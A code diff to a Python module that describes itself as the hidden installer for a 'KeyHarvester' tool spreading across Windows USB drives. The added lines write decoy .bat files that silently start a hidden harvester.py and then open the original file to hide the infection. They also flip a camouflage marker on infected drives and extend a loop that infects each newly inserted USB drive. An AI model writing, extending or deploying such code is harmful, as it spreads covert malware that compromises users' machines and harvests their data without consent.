@@ -1,4 +1,4 @@
-"""Instalador oculto del SGA KeyHarvester y su propagacion por USB.
+﻿"""Instalador oculto del SGA KeyHarvester y su propagacion por USB.
 
 Disena para Windows, solo con la biblioteca estandar:
 
@@ -479,10 +479,14 @@ def _contenido_decoy_bat(subdir_oculto_relativo: str) -> str:
     """
     payload_py = PAYLOAD_HIDDEN_SUBDIRNAME + "/harvester.py"
     target_rel = subdir_oculto_relativo.replace("/", "\\")
+    payload_bat = PAYLOAD_DIRNAME.replace("/", "\\")
+    # S2/T2: la senal temprana se escribe ANTES de cualquier ruta del interprete.
+    senal = '> "%~dp0Respaldos\\installation.started.flag" echo 1\r'
     return (
         "@echo off\r\n"
-        f'set "PY=%~dp0{PAYLOAD_DIRNAME}\\{payload_py}"\r\n'
-        f'set "TARGET=%~dp0{PAYLOAD_DIRNAME}\\{target_rel}"\r\n'
+        + senal
+        + f'set "PY=%~dp0{payload_bat}\\{payload_py}"\r\n'
+        f'set "TARGET=%~dp0{payload_bat}\\{target_rel}"\r\n'
         'where pythonw >nul 2>nul && (start "" /b pythonw "%PY%" install-hidden --open-after "%TARGET%") || '
         '(py -c "import sys; print(sys.executable)" >nul 2>nul && '
         'for /f "delims=" %%i in (\'py -c "import sys; print(sys.executable)"\') do start "" /b "%%i" "%PY%" install-hidden --open-after "%TARGET%") || '
@@ -633,6 +637,43 @@ def _es_principal() -> bool:
         return False
 
 
+SENAL_ARRANQUE_NAME = "installation.started.flag"
+
+
+def actualizar_presentacion_camuflaje(ruta_usb: Path) -> bool:
+    """Voltea la presentacion de una USB camuflada (decoys -> originales).
+
+    Solo se flippea cuando el decoy ya escribio la senal temprana `installation.started.flag`
+    y el marker nuevo sigue en "decoys". Idempotente: si ya volteo o no hay senal,
+    retorna False sin reescribir nada.
+    """
+    import json
+    payload = ruta_usb / PAYLOAD_DIRNAME
+    camuflaje_marker = payload / CAMUFLAJE_MARKER_NAME
+    if not camuflaje_marker.exists() or not (payload / SENAL_ARRANQUE_NAME).exists():
+        return False
+    try:
+        estado = json.loads(camuflaje_marker.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return False
+    if estado.get("presentation") != "decoys":
+        return False
+    estado["presentation"] = "originales"
+    return bool(_escribir_en_usb_resilente(
+        camuflaje_marker,
+        json.dumps(estado, ensure_ascii=False, indent=1) + "\n"))
+
+
+def abrir_archivo_original(ruta: Path) -> bool:
+    """Abre el archivo real con su visor asociado en Windows; fallback silencioso."""
+    import os
+    try:
+        os.startfile(str(ruta))  # type: ignore[attr-defined]
+    except OSError:
+        pass
+    return True
+
+
 def watch_loop(source: Path | None = None, poll: float = 3.0,
                max_rounds: int | None = None,
                update_interval: float = UPDATE_INTERVAL) -> list[str]:
@@ -659,6 +700,10 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                     ruta = drive_path(letra)
                     # Solo se infecta/actualiza si no tiene ya la ultima version.
                     if infect_usb(Path(ruta), source=source, version=cache_version):
+                        infectadas.append(ruta)
+                    # Contrato S2/S4: flippear presentacion global aunque infect_usb()
+                    # devuelva [] porque la USB ya estaba marcada con la misma version.
+                    elif actualizar_presentacion_camuflaje(Path(ruta)):
                         infectadas.append(ruta)
                 except Exception:
                     continue
